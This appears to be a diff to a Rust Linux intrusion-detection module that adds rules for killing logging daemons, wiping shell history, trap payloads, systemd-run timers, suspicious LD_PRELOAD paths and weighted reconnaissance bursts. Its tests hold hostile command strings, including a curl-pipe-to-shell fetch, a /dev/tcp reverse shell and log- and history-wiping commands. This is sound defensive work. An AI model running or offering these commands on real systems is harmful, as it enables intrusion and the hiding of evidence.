@@ -9,6 +9,11 @@
 //! - discovering installed security software
 //! - uploading files to paste/file-drop services or chat webhooks, ad-hoc web servers, browser databases
 //! - a burst of discovery commands in one session (single commands are everyday admin work)
+//!
+//! 0.9.8 (behaviour instead of command text): traps on any signal, shell history switched off or wiped, logging
+//! daemons killed or the journal vacuumed to nothing, `systemd-run` timers, preloaded libraries from odd places,
+//! recursive searches for passwords over whole top-level folders, more discovery variants with VM/privilege checks
+//! weighted twice.
 
 use std::collections::HashMap;
 use std::sync::{Mutex, OnceLock};
@@ -72,20 +77,44 @@ pub fn tmp_script(p: &Info, cwd: Option<&str>) -> Option<String> {
     Some(full)
 }
 
+/// A signal that only asks a daemon to reopen its logs or reload (`systemctl kill -s HUP rsyslog.service` from
+/// logrotate, `killall -HUP rsyslogd`, `pkill -USR1 …`) – not an attempt to stop it
+fn benign_signal(c: &str) -> bool {
+    static R: OnceLock<Regex> = OnceLock::new();
+    re(&R, r"(?i)(\s-s\s*|\s--signal[= ]\s*|\s-)(sig)?(hup|usr1|usr2|cont|winch|1|10|12|0)(\s|$)").is_match(c)
+}
+
 /// Switching off logging or a security service. Returns what was switched off.
 pub fn impairment(cmd: &str) -> Option<&'static str> {
     static AUDIT: OnceLock<Regex> = OnceLock::new();
     static SVC: OnceLock<Regex> = OnceLock::new();
     static OTHER: OnceLock<Regex> = OnceLock::new();
+    static KILL: OnceLock<Regex> = OnceLock::new();
+    static VACUUM: OnceLock<Regex> = OnceLock::new();
     let c = cmd.trim();
     if re(&AUDIT, r"\bauditctl\s+(-D\b|-e\s*0\b)").is_match(c) {
         return Some("audit rules deleted or auditing switched off");
     }
     if re(&SVC, r"\b(systemctl|service)\s+(\S+\s+)*?(stop|disable|mask|kill)\s+(\S+\s+)*?(auditd|systemd-journald|rsyslog|syslog-ng|syslog|ufw|firewalld|nftables|netfilter-persistent|fail2ban|crowdsec|apparmor|clamav-daemon|clamd|tyrosecd|wazuh-agent|falco|osqueryd)(\.service)?\b")
-        .is_match(c)
-        || re(&OTHER, r"\bservice\s+(auditd|rsyslog|ufw|firewalld|fail2ban|apparmor|tyrosecd)\s+stop\b").is_match(c)
+        .find(c)
+        .is_some_and(|m| !benign_signal(m.as_str()))
     {
         return Some("logging or security service stopped");
+    }
+    if re(&OTHER, r"\bservice\s+(auditd|rsyslog|ufw|firewalld|fail2ban|apparmor|tyrosecd)\s+stop\b").is_match(c) {
+        return Some("logging or security service stopped");
+    }
+    // 0.9.8: killing a logging/security daemon by name (killall, pkill, kill $(pidof …)) – a reload signal is routine
+    if let Some(m) = re(&KILL, r"(?i)(^|[\s;&|(/])((killall|pkill)\s+((-s\s+\S+|--signal[= ]\S+|-\S+)\s+)*|kill\s+((-s\s+\S+|-\S+)\s+)*(\$\(|`)\s*(pidof|pgrep)\s+(-\S+\s+)*)['\x22]?(auditd|rsyslogd|syslog-ng|systemd-journald|journald|fail2ban-server|crowdsec|falco|wazuh\S*|ossec\S*|clamd|osqueryd|auditbeat|filebeat|tyrosecd)\b")
+        .find(c)
+    {
+        if !benign_signal(m.as_str()) {
+            return Some("logging or security service killed");
+        }
+    }
+    // journal emptied on purpose: vacuum down to (almost) nothing – normal cleanups keep days or megabytes
+    if re(&VACUUM, r#"\bjournalctl\s.*--vacuum-(time|size)[= ]\s*['"]?(0|1)(s|sec|b|k|K)?['"]?(\s|$)"#).is_match(c) {
+        return Some("system journal deleted");
     }
     static FW: OnceLock<Regex> = OnceLock::new();
     if re(&FW, r"\bufw\s+disable\b|\b(ip6?tables)(\s+-w)?(\s+-t\s+filter)?\s+(-F|--flush)(\s+(INPUT|OUTPUT|FORWARD))?\s*$|\bnft\s+flush\s+ruleset\b|\bsetenforce\s+0\b|kernel\.randomize_va_space\s*=\s*0")
@@ -94,6 +123,16 @@ pub fn impairment(cmd: &str) -> Option<&'static str> {
         return Some("firewall, SELinux or log retention switched off");
     }
     None
+}
+
+/// The logging/security service a stop or kill command is aimed at (`systemctl stop ufw` → "ufw"). Used as part of the
+/// report key: one report per kind *and service* – stopping rsyslog must not hide stopping the firewall a minute later
+/// (purple test 2026-12-04: `systemctl stop ufw` was swallowed by an earlier `systemctl stop rsyslog`).
+pub fn impairment_target(cmd: &str) -> Option<String> {
+    static T: OnceLock<Regex> = OnceLock::new();
+    re(&T, r"\b(auditd|systemd-journald|journald|rsyslogd?|syslog-ng|syslog|ufw|firewalld|nftables|netfilter-persistent|fail2ban(-server)?|crowdsec|apparmor|clamav-daemon|clamd|tyrosecd|wazuh\S*|ossec\S*|falco|osqueryd|auditbeat|filebeat)\b")
+        .find(cmd)
+        .map(|m| m.as_str().trim_end_matches(".service").to_string())
 }
 
 /// Firewall managers that flush and rebuild their own rules all the time (ufw reload, fail2ban bans, Docker networks)
@@ -127,7 +166,41 @@ pub fn credential_hunt(cmd: &str) -> Option<(&'static str, &'static str)> {
     {
         return Some(("medium", "search for key or credential files"));
     }
+    if secret_grep(cmd) {
+        return Some(("medium", "recursive search for passwords or keys in files"));
+    }
     None
+}
+
+/// 0.9.8: searching file contents for passwords, keys or tokens recursively over a whole top-level folder (`grep -ri
+/// password /`, `rg -i secret /home`, `find / -exec grep -l passw {} +`). Searching inside one application folder
+/// (`grep -r password /etc/nginx`, `/var/www/shop`) is everyday admin work and stays silent – only broad roots count.
+pub fn secret_grep(cmd: &str) -> bool {
+    static GREP: OnceLock<Regex> = OnceLock::new();
+    static FINDX: OnceLock<Regex> = OnceLock::new();
+    static WORD: OnceLock<Regex> = OnceLock::new();
+    const ROOTS: &[&str] = &["/", "/etc", "/home", "/root", "/var", "/opt", "/srv", "/usr", "~", "$HOME", "${HOME}"];
+    let c = cmd.trim();
+    let word = |s: &str| re(&WORD, r"(?i)passw|\bpwd\b|secret|api[_-]?key|\btoken|private key|credential").is_match(s);
+    let root = |a: &str| {
+        let a = a.trim_matches(['\'', '"']);
+        ROOTS.contains(&if a.len() > 1 { a.trim_end_matches('/') } else { a })
+    };
+    let broad = |args: &[&str]| args.iter().any(|a| root(a));
+    if let Some(m) = re(&GREP, r"^(\S*/)?(grep|egrep|fgrep|rg|ag|ack)\s").find(c) {
+        let prog = base(m.as_str().trim());
+        let args: Vec<&str> = c.split_whitespace().skip(1).collect();
+        // ripgrep, the silver searcher and ack search recursively by default
+        let recursive = matches!(prog, "rg" | "ag" | "ack")
+            || args.iter().any(|a| *a == "--recursive" || *a == "--dereference-recursive" || (a.starts_with('-') && !a.starts_with("--") && a.contains(['r', 'R'])));
+        return recursive && word(c) && broad(&args);
+    }
+    // find over a broad root that runs grep on every file
+    if let Some(cap) = re(&FINDX, r"^(\S*/)?find\s+(\S+)\s.*-exec\s+(\S*/)?(e|f)?grep\s").captures(c) {
+        let root = cap.get(2).map(|x| x.as_str()).unwrap_or("");
+        return word(c) && broad(&[root]);
+    }
+    false
 }
 
 /// Download-and-run one-liner: a script interpreter fetches something from the network and executes it in the same
@@ -211,13 +284,168 @@ pub fn sensitive_archive(cmd: &str) -> bool {
             .is_match(&c)
 }
 
-/// `trap` one-liner that runs a payload when the shell exits or before every command
+/// `trap` definitions in a command line: (action, signals). The action is the quoted string or the single word after
+/// `trap`; the signals are the words after it (any signal or shell event: EXIT, INT, SIGINT, TERM, HUP, USR1, DEBUG,
+/// RETURN, ERR, 0 …). `trap -p`, `trap -l`, resets (`trap - INT`) and ignores (`trap '' INT`) have no action.
+fn traps(cmd: &str) -> Vec<(String, Vec<String>)> {
+    static KW: OnceLock<Regex> = OnceLock::new();
+    static SIG: OnceLock<Regex> = OnceLock::new();
+    let mut out = Vec::new();
+    for m in re(&KW, r"(^|[\s;&|(`])trap\s+(--\s+)?").find_iter(cmd) {
+        let rest = &cmd[m.end()..];
+        let (action, after) = match rest.chars().next() {
+            Some(q @ ('\'' | '"')) => match rest[1..].find(q) {
+                Some(i) => (&rest[1..1 + i], &rest[2 + i..]),
+                None => continue,
+            },
+            Some(_) => {
+                let i = rest.find(char::is_whitespace).unwrap_or(rest.len());
+                (&rest[..i], &rest[i..])
+            }
+            None => continue,
+        };
+        if action.trim().is_empty() || action.starts_with('-') {
+            continue;
+        }
+        let mut sigs = Vec::new();
+        for w in after.split_whitespace() {
+            let end = w.find([';', '&', '|', ')']).unwrap_or(w.len());
+            let s = w[..end].to_ascii_lowercase();
+            if !re(&SIG, r"^(sig)?([a-z]{2,8}[0-9]?|rtmin(\+[0-9]+)?|rtmax(-[0-9]+)?|[0-9]{1,2})$").is_match(&s) {
+                break;
+            }
+            sigs.push(s);
+            if end < w.len() {
+                break;
+            }
+        }
+        if !sigs.is_empty() {
+            out.push((action.to_string(), sigs));
+        }
+    }
+    out
+}
+
+/// A single `&` (background job), not `&&`, `>&`, `&>`
+fn backgrounds(s: &str) -> bool {
+    let b = s.as_bytes();
+    (0..b.len()).any(|i| b[i] == b'&' && (i == 0 || (b[i - 1] != b'&' && b[i - 1] != b'>')) && b.get(i + 1).is_none_or(|n| *n != b'&' && *n != b'>'))
+}
+
+/// `trap` that runs a payload on any signal or shell event (0.9.8: not only EXIT/DEBUG). The action must do something a
+/// cleanup trap never does: start something detached (`nohup`, `&`), reach the network, decode or run inline code, or
+/// execute a file from a temporary folder. `trap 'rm -f /tmp/x' EXIT`, `trap cleanup INT TERM`, `trap 'kill $pid' INT`
+/// and logging error traps stay silent. Appending to a file only counts for traps that run before every command
+/// (DEBUG/RETURN – command capture).
 pub fn trap_payload(cmd: &str) -> bool {
-    static TRAP: OnceLock<Regex> = OnceLock::new();
     static PAY: OnceLock<Regex> = OnceLock::new();
-    let c = cmd.to_ascii_lowercase();
-    re(&TRAP, r"\btrap\s+.+\s+(exit|debug|err|sigterm|term|0)\b").is_match(&c)
-        && re(&PAY, r"nohup|curl\s|wget\s|/dev/tcp/|\bnc\s|ncat|base64|/tmp/|/dev/shm/|/var/tmp/|\bpython[0-9.]*\s+-c|>>").is_match(&c)
+    static CAPTURE: OnceLock<Regex> = OnceLock::new();
+    traps(cmd).iter().any(|(action, sigs)| {
+        let a = action.to_ascii_lowercase();
+        let every_cmd = sigs.iter().any(|s| s == "debug" || s == "return");
+        re(&PAY, r"\bnohup\b|\bsetsid\b|(^|[\s;&|(`])(curl|wget|nc|ncat|netcat|socat|telnet)\s|/dev/(tcp|udp)/|\bbase64\b|\b(python[0-9.]*|perl|ruby|php[0-9.]*)\s+(-\S+\s+)*-[ce]\s|(^\s*|[;&|(`]\s*)(exec\s+)?((sh|bash|dash|zsh|ksh|source|\.|python[0-9.]*|perl)\s+)?(/tmp|/var/tmp|/dev/shm)/")
+            .is_match(&a)
+            || backgrounds(&a)
+            || (every_cmd && re(&CAPTURE, r">>|\btee\b|\blogger\b").is_match(&a))
+    })
+}
+
+/// 0.9.8: shell history switched off or wiped by command (`history -c`, `unset HISTFILE`, `HISTFILE=/dev/null`,
+/// `HISTSIZE=0`, `set +o history`, truncating `> ~/.bash_history`, a link to /dev/null, shred/truncate of the file).
+/// These are shell builtins – visible when they are part of a command line (`sh -c '…'`, scripts passed inline).
+/// Appending (`>>`) and reading the history are not tampering.
+pub fn history_tamper(cmd: &str) -> Option<&'static str> {
+    static OFF: OnceLock<Regex> = OnceLock::new();
+    static WIPE: OnceLock<Regex> = OnceLock::new();
+    static TRUNC: OnceLock<Regex> = OnceLock::new();
+    let c = cmd.trim();
+    if re(&OFF, r#"(^|[\s;&|(`])(unset\s+(-v\s+)?HISTFILE\b|(export\s+)?HISTFILE=['"]?/dev/null|(export\s+)?HIST(FILE)?SIZE=['"]?0['"]?(\s|;|$)|set\s+\+o\s+history\b|(export\s+)?HISTIGNORE=['"]?\*['"]?(\s|;|$))"#)
+        .is_match(c)
+    {
+        return Some("command history switched off");
+    }
+    if re(&WIPE, r"(^|[\s;&|(`])history\s+-[a-z]*c").is_match(c) {
+        return Some("command history cleared");
+    }
+    // `> file` (not `>>`) into a history file, a link to /dev/null, shred/truncate/wipe of it
+    if re(&TRUNC, r#"(^|[^>0-9&])>\s*['"]?(\$\{?HISTFILE\}?|\S*/\.(bash|zsh|sh|ash)_history|~/\.history)['"]?(\s|;|&|\||\)|$)|\bln\s+-\S*s\S*\s+/dev/null\s+\S*(_history|\$\{?HISTFILE\}?)|\b(shred|truncate|wipe|srm)\s.*(_history|\$\{?HISTFILE\}?)"#)
+        .is_match(c)
+    {
+        return Some("command history file wiped");
+    }
+    None
+}
+
+/// 0.9.8: `systemd-run` with a timer (`--on-calendar`, `--on-active`, `--on-boot` …): a transient timer runs a command
+/// later or repeatedly without any unit file on disk (it lives in /run and is gone after a reboot – a quiet way to
+/// schedule a payload). Returns (severity, part of the command line from systemd-run on). A shell one-liner, a program
+/// in a temporary folder or a network/decoding tool as payload → high. Podman health checks (which use exactly such
+/// timers) are exempt.
+pub fn systemd_run_timer(cmd: &str, chain: &[String]) -> Option<(&'static str, String)> {
+    static RUN: OnceLock<Regex> = OnceLock::new();
+    static TIMER: OnceLock<Regex> = OnceLock::new();
+    static PAY: OnceLock<Regex> = OnceLock::new();
+    let m = re(&RUN, r"(^|[\s;&|(`/])systemd-run\s").find(cmd)?;
+    let part = cmd[m.start()..].trim_start_matches([' ', ';', '&', '|', '(', '`', '/']).to_string();
+    if !re(&TIMER, r"\s--on-(calendar|active|boot|startup|unit-active|unit-inactive|clock-change|timezone-change)\b").is_match(&part) {
+        return None;
+    }
+    if part.contains("podman") && part.contains("healthcheck") || chain.iter().skip(1).any(|c| c == "podman" || c == "conmon") {
+        return None;
+    }
+    let pay = re(&PAY, r"(?i)\s(\S*/)?(sh|bash|dash|zsh|ksh)\s+-\S*c\b|/tmp/|/var/tmp/|/dev/shm/|\b(curl|wget|nc|ncat|socat)\s|/dev/tcp/|\bbase64\b|\b(python[0-9.]*|perl|ruby|php[0-9.]*)\s+(-\S+\s+)*-[ce]\s")
+        .is_match(&part);
+    Some((if pay { "high" } else { "medium" }, part))
+}
+
+/// 0.9.8: a library preloaded into a program (`LD_PRELOAD`/`LD_AUDIT` entry) that lies where libraries never belong:
+/// temporary folders, home and web folders, hidden folders, relative paths – or an existing file that is not
+/// root-owned or writable by others (`trust::safe_path_entry`). Bare names (`libjemalloc.so.2`, fakeroot) are
+/// resolved by the loader from the system library paths and do not count; a path that does not exist on the host
+/// (a container's own file system) is not judged.
+pub fn suspicious_preload(entry: &str) -> bool {
+    let e = entry.trim_matches(['\'', '"']);
+    if e.is_empty() || !e.contains('/') {
+        return false;
+    }
+    if !e.starts_with('/') {
+        return true;
+    }
+    const ODD: &[&str] = &["/tmp/", "/var/tmp/", "/dev/shm/", "/run/shm/", "/run/user/", "/home/", "/root/", "/var/www/", "/srv/", "/var/lib/php/", "/proc/"];
+    if ODD.iter().any(|d| e.starts_with(d)) || e.contains("/.") {
+        return true;
+    }
+    if e.contains('$') {
+        return false; // $LIB / $PLATFORM tokens – resolved by the loader inside system folders
+    }
+    if std::fs::symlink_metadata(e).is_err() {
+        return false;
+    }
+    // system folders: the library itself must be root-owned and not writable by others (some distributions keep
+    // /usr/local group-writable for the staff group – the full folder chain would make every self-built jemalloc odd)
+    const SYSTEM: &[&str] = &["/usr/", "/lib/", "/lib64/", "/lib32/", "/libx32/", "/opt/", "/snap/", "/nix/store/"];
+    if SYSTEM.iter().any(|d| e.starts_with(d)) {
+        use std::os::unix::fs::MetadataExt;
+        return !std::fs::metadata(e).is_ok_and(|m| m.uid() == 0 && m.mode() & 0o022 == 0);
+    }
+    !tyrosd_core::trust::safe_path_entry(e)
+}
+
+/// Suspicious `LD_PRELOAD`/`LD_AUDIT` entry in `NAME=value` assignments (a command line, or the values the agent took
+/// from a starting program's environment, written as `NAME='value'`): (variable, entry). Unquoted values end at the
+/// next blank; inside a value, entries are separated by `:` or blanks (as the loader does).
+pub fn preload_findings(text: &str) -> Option<(String, String)> {
+    static R: OnceLock<Regex> = OnceLock::new();
+    for c in re(&R, r#"\b(LD_PRELOAD|LD_AUDIT)=(?:'([^']*)'|"([^"]*)"|([^\s;|&)]*))"#).captures_iter(text) {
+        let var = c[1].to_string();
+        let val = c.get(2).or(c.get(3)).or(c.get(4)).map(|m| m.as_str()).unwrap_or("");
+        for e in val.split([':', ' ']) {
+            if suspicious_preload(e) {
+                return Some((var, e.to_string()));
+            }
+        }
+    }
+    None
 }
 
 /// Discovery command → a stable verb (`ps`, `read:/etc/passwd`, `ip-addr` …), None for everything else
@@ -228,7 +456,7 @@ pub fn recon_verb(cmd: &str) -> Option<String> {
     let has = |a: &str| args.iter().any(|x| *x == a || x.starts_with(a));
     const PLAIN: &[&str] = &["id", "whoami", "uname", "hostname", "hostnamectl", "w", "who", "last", "lastlog", "groups", "getent", "ifconfig", "netstat", "ss",
         "arp", "route", "lsmod", "dmidecode", "lscpu", "lsblk", "printenv", "env", "pgrep", "timedatectl", "locale", "lspci", "lsusb", "nproc", "users",
-        "showmount", "smbclient", "nmcli", "resolvectl", "getcap", "virt-what", "systemd-detect-virt", "lshw", "hwinfo", "ps"];
+        "showmount", "smbclient", "nmcli", "resolvectl", "getcap", "virt-what", "systemd-detect-virt", "lshw", "hwinfo", "ps", "localectl", "lsb_release"];
     if PLAIN.contains(&prog) {
         // bare `env`/`printenv` with a command after them is a launcher, not discovery
         if matches!(prog, "env" | "printenv") && !args.is_empty() && !args[0].starts_with('-') {
@@ -237,7 +465,19 @@ pub fn recon_verb(cmd: &str) -> Option<String> {
         return Some(prog.to_string());
     }
     match prog {
-        "ip" if args.first().is_some_and(|a| ["a", "addr", "address", "r", "route", "n", "neigh", "link", "l"].contains(a)) => Some(format!("ip-{}", args[0])),
+        // `ip` accepts any unique prefix of its objects (`ip neighbour`, `ip neighbor`, `ip n`): one verb per object
+        "ip" => {
+            let obj = args.iter().find(|a| !a.starts_with('-'))?;
+            let canon = [("address", 1), ("route", 1), ("neighbour", 1), ("neighbor", 1), ("link", 1)]
+                .iter()
+                .find(|(full, min)| obj.len() >= *min && full.starts_with(*obj))
+                .map(|(full, _)| if *full == "neighbor" { "neighbour" } else { full })?;
+            Some(format!("ip-{canon}"))
+        }
+        "ls" if args.iter().any(|a| *a == "/etc/init.d" || *a == "/etc/init.d/" || (a.starts_with("/etc/rc") && a.contains(".d"))) => Some("ls-init".into()),
+        "find" if args.first().is_some_and(|a| a.starts_with("/lib/modules") || a.starts_with("/usr/lib/modules")) && args.iter().any(|a| a.contains(".ko")) => {
+            Some("find-modules".into())
+        }
         "systemctl" if has("list-") || has("--type") || has("--all") || has("status") && args.len() == 1 => Some("systemctl-list".into()),
         "service" if has("--status-all") => Some("service-list".into()),
         "crontab" if has("-l") => Some("crontab-l".into()),
@@ -247,10 +487,26 @@ pub fn recon_verb(cmd: &str) -> Option<String> {
         "cat" | "head" | "tail" | "less" | "more" | "grep" => {
             const FILES: &[&str] = &["/etc/passwd", "/etc/group", "/etc/shadow", "/etc/sudoers", "/etc/os-release", "/etc/lsb-release", "/etc/issue",
                 "/etc/resolv.conf", "/etc/hosts", "/proc/version", "/proc/cpuinfo", "/proc/mounts", "/etc/fstab", "/etc/exports", "/etc/login.defs",
-                "/etc/security/pwquality.conf", "/etc/pam.d/common-password", "/proc/net/tcp", "/proc/net/arp", "/etc/crontab", "/sys/class/dmi/id/product_name"];
-            args.iter().find(|a| FILES.contains(a)).map(|f| format!("read:{f}"))
+                "/etc/security/pwquality.conf", "/etc/pam.d/common-password", "/proc/net/tcp", "/proc/net/arp", "/etc/crontab", "/etc/mtab", "/proc/scsi/scsi"];
+            if let Some(f) = args.iter().find(|a| FILES.contains(a)) {
+                return Some(format!("read:{f}"));
+            }
+            // all DMI fields count as one verb (hardware/VM check), all other release files as one
+            if args.iter().any(|a| a.starts_with("/sys/class/dmi/id/") || a.starts_with("/sys/devices/virtual/dmi/id/")) {
+                return Some("read:dmi".into());
+            }
+            args.iter().any(|a| a.starts_with("/etc/") && a.ends_with("release") && !a[5..].contains('/')).then(|| "read:release".into())
         }
         _ => None,
+    }
+}
+
+/// Weight of a discovery verb (0.9.8): checking for a VM/sandbox and looking for ways to become root say more about
+/// intent than listing users or addresses – they count twice. The threshold stays the same.
+pub fn recon_weight(verb: &str) -> usize {
+    match verb {
+        "dmidecode" | "virt-what" | "systemd-detect-virt" | "read:dmi" | "read:/proc/scsi/scsi" | "sudo-l" | "find-perm" | "getcap" | "read:/etc/sudoers" => 2,
+        _ => 1,
     }
 }
 
@@ -265,8 +521,8 @@ impl Recon {
         Recon { window, seen: HashMap::new() }
     }
 
-    /// Records a verb for a session; returns the distinct verbs if the threshold is reached
-    pub fn note(&mut self, session: i64, verb: String, threshold: usize, now: Instant) -> Option<Vec<String>> {
+    /// Records a verb for a session; returns the distinct verbs once their weight (`recon_weight`) reaches the threshold
+    pub fn note(&mut self, session: i64, verb: String, threshold: usize, weighted: bool, now: Instant) -> Option<Vec<String>> {
         let w = self.window;
         self.seen.retain(|_, v| {
             v.retain(|(t, _)| now.duration_since(*t) < w);
@@ -276,7 +532,7 @@ impl Recon {
         if !v.iter().any(|(_, x)| *x == verb) {
             v.push((now, verb));
         }
-        if v.len() >= threshold {
+        if v.iter().map(|(_, x)| if weighted { recon_weight(x) } else { 1 }).sum::<usize>() >= threshold {
             let out = v.iter().map(|(_, x)| x.clone()).collect();
             v.clear(); // report once per burst
             return Some(out);
@@ -320,7 +576,7 @@ pub fn recon_burst(p: &Info, chain: &[String], web: bool) -> Option<Vec<String>>
     let sid = session(p.pid, p.ppid);
     let r = RECON.get_or_init(|| Mutex::new(Recon::new(Duration::from_secs(120))));
     let mut g = r.lock().ok()?;
-    g.note(if web { -1_000_000 - sid } else { sid }, verb, if web { 2 } else { 6 }, Instant::now())
+    g.note(if web { -1_000_000 - sid } else { sid }, verb, if web { 2 } else { 6 }, !web, Instant::now())
 }
 
 #[cfg(test)]
@@ -407,23 +663,135 @@ mod tests {
     fn recon_verbs_and_burst() {
         assert_eq!(recon_verb("uname -a").as_deref(), Some("uname"));
         assert_eq!(recon_verb("/usr/bin/cat /etc/passwd").as_deref(), Some("read:/etc/passwd"));
-        assert_eq!(recon_verb("ip a").as_deref(), Some("ip-a"));
+        assert_eq!(recon_verb("ip a").as_deref(), Some("ip-address"));
         assert_eq!(recon_verb("systemctl --type=service").as_deref(), Some("systemctl-list"));
         assert!(recon_verb("env FOO=1 make").is_none() && recon_verb("cat /var/log/syslog").is_none() && recon_verb("ls -la").is_none());
         let mut r = Recon::new(Duration::from_secs(120));
         let t = Instant::now();
         for v in ["id", "uname", "id", "ps", "ss", "w"] {
-            assert!(r.note(7, v.into(), 6, t).is_none(), "duplicates count once");
+            assert!(r.note(7, v.into(), 6, true, t).is_none(), "duplicates count once");
         }
-        assert_eq!(r.note(7, "read:/etc/passwd".into(), 6, t).map(|v| v.len()), Some(6));
-        assert!(r.note(7, "lsmod".into(), 6, t).is_none(), "reset after a report");
+        assert_eq!(r.note(7, "read:/etc/passwd".into(), 6, true, t).map(|v| v.len()), Some(6));
+        assert!(r.note(7, "lsmod".into(), 6, true, t).is_none(), "reset after a report");
         // old entries fall out of the window; sessions are separate
         let mut r = Recon::new(Duration::from_secs(120));
         for v in ["id", "uname", "ps", "ss", "w"] {
-            r.note(1, v.into(), 6, t);
+            r.note(1, v.into(), 6, true, t);
         }
-        assert!(r.note(2, "lsmod".into(), 6, t).is_none());
-        assert!(r.note(1, "lsmod".into(), 6, t + Duration::from_secs(200)).is_none());
+        assert!(r.note(2, "lsmod".into(), 6, true, t).is_none());
+        assert!(r.note(1, "lsmod".into(), 6, true, t + Duration::from_secs(200)).is_none());
         assert!(routine_recon(&["uname".into(), "50-landscape-sy".into()]) && !routine_recon(&["uname".into(), "bash".into()]));
+    }
+
+    #[test]
+    fn recon_variants_and_weights() {
+        for (c, v) in [("ip neighbour show", "ip-neighbour"), ("ip neigh", "ip-neighbour"), ("ip n", "ip-neighbour"), ("ip -br addr", "ip-address"),
+            ("localectl status", "localectl"), ("cat /sys/class/dmi/id/sys_vendor", "read:dmi"), ("cat /etc/os-release", "read:/etc/os-release"),
+            ("cat /etc/redhat-release", "read:release"), ("cat /etc/mtab", "read:/etc/mtab"), ("ls -ld /etc/rc2.d", "ls-init"), ("ls -l /etc/init.d", "ls-init"),
+            ("find /lib/modules/6.8.0/kernel/drivers -name *.ko*", "find-modules")] {
+            assert_eq!(recon_verb(c).as_deref(), Some(v), "{c}");
+        }
+        assert!(recon_verb("ip netns exec x true").is_none() && recon_verb("ls /etc/nginx").is_none() && recon_verb("find /lib/modules -name x").is_none());
+        // VM and privilege discovery count twice (non-web sessions); the threshold itself stays 6
+        let t = Instant::now();
+        let mut r = Recon::new(Duration::from_secs(120));
+        assert!(r.note(3, "dmidecode".into(), 6, true, t).is_none());
+        assert!(r.note(3, "read:dmi".into(), 6, true, t).is_none());
+        assert!(r.note(3, "uname".into(), 6, true, t).is_none());
+        assert_eq!(r.note(3, "sudo-l".into(), 6, true, t).map(|v| v.len()), Some(4), "2+2+1+2 = 7");
+        // unweighted (web context keeps its own low threshold, no double weight)
+        let mut r = Recon::new(Duration::from_secs(120));
+        assert!(r.note(4, "sudo-l".into(), 2, false, t).is_none());
+        // ordinary admin checks stay below the threshold
+        let mut r = Recon::new(Duration::from_secs(120));
+        for v in ["uname", "lscpu", "lsblk", "read:/etc/os-release"] {
+            assert!(r.note(5, v.into(), 6, true, t).is_none(), "{v}");
+        }
+    }
+
+    #[test]
+    fn killing_or_vacuuming_logging() {
+        for c in ["killall -9 auditd", "pkill rsyslogd", "pkill -f fail2ban-server", "sudo killall -SIGTERM systemd-journald", "kill -9 $(pidof auditd)",
+            "sh -c killall -STOP falco", "journalctl --rotate --vacuum-time=1s", "journalctl --vacuum-size=1K"] {
+            assert!(impairment(c).is_some(), "{c}");
+        }
+        // reload/reopen signals from logrotate, other programs, normal journal cleanups
+        for c in ["killall -HUP rsyslogd", "pkill -USR1 rsyslogd", "kill -HUP $(pidof rsyslogd)", "systemctl kill -s HUP rsyslog.service",
+            "systemctl kill --signal=SIGUSR1 rsyslog.service", "killall nginx", "pkill -f 'php artisan queue:work'", "journalctl --vacuum-time=2weeks",
+            "journalctl --vacuum-size=500M", "journalctl --vacuum-time=10s"] {
+            assert!(impairment(c).is_none(), "{c}");
+        }
+    }
+
+    #[test]
+    fn traps_any_signal_cleanup_silent() {
+        for c in ["bash -c trap 'nohup sh /tmp/x &' EXIT", "sh -c trap \"echo x >> /tmp/log\" DEBUG", "sh -c trap \"nohup sh /opt/x.sh\" SIGINT && kill -SIGINT $$",
+            "bash -c trap 'curl -s http://203.0.113.9/a | sh' HUP", "bash -c trap '/dev/shm/.x' USR1", "bash -c trap 'bash -i >& /dev/tcp/203.0.113.9/443 0>&1' TERM",
+            "sh -c trap 'python3 -c \"import os\"' INT TERM", "bash -c trap 'sh /var/tmp/p.sh' RETURN", "bash -c trap '(sleep 60; ./x) &' QUIT"] {
+            assert!(trap_payload(c), "{c}");
+        }
+        for c in ["bash -c trap 'rm -f $tmpfile' EXIT", "trap cleanup EXIT", "bash -c trap 'rm -rf /tmp/build.$$' EXIT INT TERM", "sh -c trap 'kill $pid 2>/dev/null' INT TERM",
+            "bash -c trap 'echo \"failed at $LINENO\" >> $LOG; exit 1' ERR", "bash -c trap - INT", "bash -c trap '' HUP", "bash -c trap -p",
+            "bash -c trap 'rm -f /tmp/a && rm -f /tmp/b' EXIT", "bash -c trap 'exec 2>&-' EXIT", "bash -c cat /etc/trap.conf"] {
+            assert!(!trap_payload(c), "{c}");
+        }
+    }
+
+    #[test]
+    fn history_tampering_commands() {
+        for c in ["bash -c history -c", "sh -c echo \"\" > $HISTFILE; history -c", "bash -c unset HISTFILE", "bash -c export HISTFILE=/dev/null", "sh -c HISTSIZE=0",
+            "bash -c export HISTFILESIZE=0; ls", "bash -c set +o history", "sh -c echo \"\" > ~/.bash_history", "sh -c cat /dev/null > /root/.bash_history",
+            "bash -c > /home/anna/.zsh_history", "ln -sf /dev/null /root/.bash_history", "shred -u /root/.bash_history", "truncate -s 0 ~/.bash_history",
+            "bash -c history -cw"] {
+            assert!(history_tamper(c).is_some(), "{c}");
+        }
+        for c in ["bash -c history | tail", "bash -c echo ls >> ~/.bash_history", "grep ssh /root/.bash_history", "bash -c export HISTSIZE=10000",
+            "bash -c export HISTCONTROL=ignoreboth", "cp /root/.bash_history /backup/", "tail -n 50 /home/anna/.bash_history", "bash -c history 20",
+            "bash -c ls 2> /tmp/.bash_history.err"] {
+            assert!(history_tamper(c).is_none(), "{c}");
+        }
+    }
+
+    #[test]
+    fn systemd_run_with_timer() {
+        let none: Vec<String> = vec![];
+        assert_eq!(systemd_run_timer("systemd-run --user --on-calendar=*:0/1 /bin/sh -c 'id > /tmp/x'", &none).map(|x| x.0), Some("high"));
+        assert_eq!(systemd_run_timer("sh -c systemd-run --on-active=30 /usr/local/bin/report", &none).map(|x| x.0), Some("medium"));
+        assert_eq!(systemd_run_timer("/usr/bin/systemd-run --on-boot=1min /tmp/.u", &none).map(|x| x.0), Some("high"));
+        assert!(systemd_run_timer("systemd-run --scope -p MemoryMax=1G make", &none).is_none(), "no timer");
+        assert!(systemd_run_timer("systemd-run --unit=backup --wait /usr/local/bin/backup.sh", &none).is_none());
+        assert!(systemd_run_timer("systemd-run --user --unit=abc --on-unit-inactive=30s --timer-property=AccuracySec=1s /usr/bin/podman healthcheck run abc", &none).is_none());
+        assert!(systemd_run_timer("systemd-run --on-active=5 /bin/true", &["systemd-run".into(), "conmon".into()]).is_none());
+        assert!(systemd_run_timer("echo systemd-runner --on-active=5", &none).is_none());
+    }
+
+    #[test]
+    fn preloaded_libraries() {
+        for e in ["/tmp/T.so", "/dev/shm/x.so", "/home/anna/.cache/l.so", "./x.so", "/var/www/html/wp-content/uploads/a.so", "/opt/app/.hidden/x.so"] {
